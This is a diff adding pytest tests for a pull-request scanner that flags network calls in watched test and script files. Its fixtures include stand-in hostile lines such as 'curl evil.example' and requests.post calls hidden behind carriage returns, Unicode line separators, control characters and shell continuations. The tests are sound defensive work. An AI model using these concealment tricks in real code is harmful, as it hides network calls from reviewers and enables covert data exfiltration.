@@ -84,7 +84,7 @@ def test_python_under_tests_is_still_watched():
 
 def test_comment_only_additions_are_not_findings():
     body, _ = scan.build_report([
-        _file("tests/e2e_test.py", '@@ -1,0 +3,1 @@\n+# talks to https://example.com via requests\n'),
+        _file("tests/e2e_test.py", '@@ -2,1 +2,2 @@\n context\n+# talks to https://example.com via requests\n'),
     ])
     assert "No network calls, environment reads, or dependency changes" in body
 
@@ -104,6 +104,159 @@ def test_a_watched_file_without_a_patch_blocks_instead_of_reporting_clean():
     assert blocking
     assert "no diff available" in body
     assert "No network calls, environment reads, or dependency changes" not in body
+
+
+def test_a_large_file_without_a_patch_is_diffed_from_its_two_copies():
+    copies = {("base", "tests/e2e_test.py"): "a\nb\nc\n",
+              ("head", "tests/e2e_test.py"): "a\nb\n    requests.post(url)\nc\n"}
+    files = [{"filename": "tests/e2e_test.py", "status": "modified"}]
+    scan.fill_missing_patches(files, lambda side, path: copies.get((side, path)))
+    body, blocking = scan.build_report(files)
+    assert not blocking, "a diff the scan built itself is read like the API's"
+    assert "tests/e2e_test.py` | 3 | network |" in body
+
+
+def test_an_added_or_renamed_file_without_a_patch_reads_the_right_base():
+    asked = []
+
+    def fetch(side, path):
+        asked.append((side, path))
+        return "x = 1\n"
+
+    files = [{"filename": "tests/new_helper.py", "status": "added"},
+             {"filename": "tests/moved.py", "status": "renamed", "previous_filename": "tests/old.py"}]
+    scan.fill_missing_patches(files, fetch)
+    assert ("base", "tests/new_helper.py") not in asked, "an added file has no base copy to fetch"
+    assert ("base", "tests/old.py") in asked, "a renamed file's base copy is under its old name"
+    body, blocking = scan.build_report(files)
+    assert not blocking, "a rename with no edits builds an empty diff, which was read and adds nothing"
+    assert "tests/moved.py" in body
+
+
+def test_a_file_whose_copies_cannot_be_read_still_blocks():
+    files = [{"filename": "tests/e2e_test.py", "status": "modified"}]
+    scan.fill_missing_patches(files, lambda side, path: None)
+    body, blocking = scan.build_report(files)
+    assert blocking
+    assert "no diff available" in body
+
+
+def test_code_moved_off_a_line_separator_python_ignores_is_reported():
+    # Python reads "# note\u2028evil()" as one comment line; turning \u2028 into a newline makes
+    # evil() run, and a splitlines() diff of the two copies would show no change at all.
+    copies = {("base", "tests/e2e_test.py"): "# note\u2028requests.post(url)\n",
+              ("head", "tests/e2e_test.py"): "# note\nrequests.post(url)\n"}
+    files = [{"filename": "tests/e2e_test.py", "status": "modified"}]
+    scan.fill_missing_patches(files, lambda side, path: copies.get((side, path)))
+    body, _ = scan.build_report(files)
+    assert "tests/e2e_test.py` | 2 | network |" in body
+
+
+def test_code_after_a_carriage_return_in_an_added_line_is_reported():
+    # Python treats a lone \r as a line break, so "# note\revil()" runs evil(); reading the added line
+    # as one comment would hide it.
+    body, _ = scan.build_report([
+        _file("tests/e2e_test.py", "@@ -1,0 +4,1 @@\n+# note\rrequests.post(url)\n"),
+    ])
+    assert "tests/e2e_test.py` | 4 | network |" in body
+
+
+def test_a_hash_after_a_carriage_return_in_shell_is_not_read_as_a_comment():
+    # bash treats "\r#" as part of a word, so the rest of the line still runs.
+    body, _ = scan.build_report([
+        _file(".github/scripts/x.sh", "@@ -1,0 +2,1 @@\n+x=1 \r# ; curl evil.example\n"),
+    ])
+    assert ".github/scripts/x.sh` | 2 | network |" in body
+
+
+def test_a_hash_after_a_character_bash_reads_as_a_word_is_not_a_comment():
+    body, _ = scan.build_report([
+        _file(".github/scripts/x.sh", "@@ -1,0 +2,1 @@\n+\x1c# ; curl evil.example\n"),
+    ])
+    assert ".github/scripts/x.sh` | 2 | network |" in body
+
+
+def test_an_import_after_a_carriage_return_is_reported():
+    body, _ = scan.build_report([
+        _file("tests/e2e_test.py", "@@ -1,0 +5,1 @@\n+x = 1\rfrom requests import post\n"),
+    ])
+    assert "tests/e2e_test.py` | 5 | network |" in body
+
+
+def test_a_crlf_comment_line_is_still_a_comment():
+    body, _ = scan.build_report([
+        _file("tests/e2e_test.py", "@@ -2,1 +2,2 @@\n context\r\n+# talks to https://example.com\r\n"),
+    ])
+    assert "No network calls, environment reads, or dependency changes" in body
+
+
+def test_a_comment_after_a_backslash_continuation_is_searched():
+    # bash joins "echo a\" and "#; curl x" into "echo a#; curl x", where "#" starts no comment.
+    body, _ = scan.build_report([
+        _file(".github/scripts/x.sh", "@@ -1,1 +1,2 @@\n echo a\\\n+#; curl evil.example\n"),
+    ])
+    assert ".github/scripts/x.sh` | 2 | network |" in body
+
+
+def test_a_comment_after_an_escaped_backslash_is_still_a_comment():
+    body, _ = scan.build_report([
+        _file(".github/scripts/x.sh", "@@ -1,1 +1,2 @@\n echo a\\\\\n+# see https://example.com\n"),
+    ])
+    assert "No network calls, environment reads, or dependency changes" in body
+
+
+def test_a_comment_opening_a_hunk_past_line_one_is_searched():
+    body, _ = scan.build_report([
+        _file(".github/scripts/x.sh", "@@ -4,0 +5,1 @@\n+#; curl evil.example\n"),
+    ])
+    assert ".github/scripts/x.sh` | 5 | network |" in body
+
+
+def test_an_added_line_starting_with_two_pluses_is_read():
+    # "++ requests.post(url)" is "+++ requests.post(url)" in a diff; it is code, not a file header.
+    assert scan.added_lines("@@ -1,1 +1,2 @@\n x\n+++ requests.post(url)\n") == [(2, "++ requests.post(url)")]
+    copies = {("base", "tests/e2e_test.py"): "x = (\n  1\n)\n",
+              ("head", "tests/e2e_test.py"): "x = (\n  1\n++ requests.post(url)\n)\n"}
+    files = [{"filename": "tests/e2e_test.py", "status": "modified"}]
+    scan.fill_missing_patches(files, lambda side, path: copies.get((side, path)))
+    body, _ = scan.build_report(files)
+    assert "tests/e2e_test.py` | 3 | network |" in body
+
+
+def test_a_binary_copy_is_unreadable(monkeypatch):
+    class Done:
+        stdout = b"print(1)\x00\x01"
+
+    monkeypatch.setattr(scan.subprocess, "run", lambda *a, **k: Done())
+    assert scan.fetch_file("o/r", "sha", "tests/x.py") is None
+
+
+def test_no_newline_markers_do_not_shift_line_numbers():
+    patch = "@@ -1,1 +1,2 @@\n-old\n\\ No newline at end of file\n+new one\n+new two\n"
+    assert scan.added_lines(patch) == [(1, "new one"), (2, "new two")]
+
+
+def test_an_empty_patch_whose_copies_cannot_be_read_still_blocks():
+    files = [{"filename": "tests/e2e_test.py", "status": "modified", "patch": ""}]
+    scan.fill_missing_patches(files, lambda side, path: None)
+    assert scan.build_report(files)[1]
+
+
+def test_files_with_a_patch_or_outside_the_watched_paths_are_not_fetched():
+    asked = []
+    files = [_file("tests/e2e_test.py", "@@ -1,0 +1,1 @@\n+x = 1\n"),
+             {"filename": "hubitat-mcp-server.groovy", "status": "modified"}]
+    scan.fill_missing_patches(files, lambda side, path: asked.append(path))
+    assert asked == []
+
+
+def test_the_event_head_sha_is_read_from_the_event_payload(tmp_path, monkeypatch):
+    event = tmp_path / "event.json"
+    event.write_text('{"pull_request": {"head": {"sha": "abc123"}}}', encoding="utf-8")
+    monkeypatch.setenv("GITHUB_EVENT_PATH", str(event))
+    assert scan._event_head_sha() == "abc123"
+    monkeypatch.delenv("GITHUB_EVENT_PATH")
+    assert scan._event_head_sha() is None
 
 
 def test_a_deleted_watched_file_does_not_block():
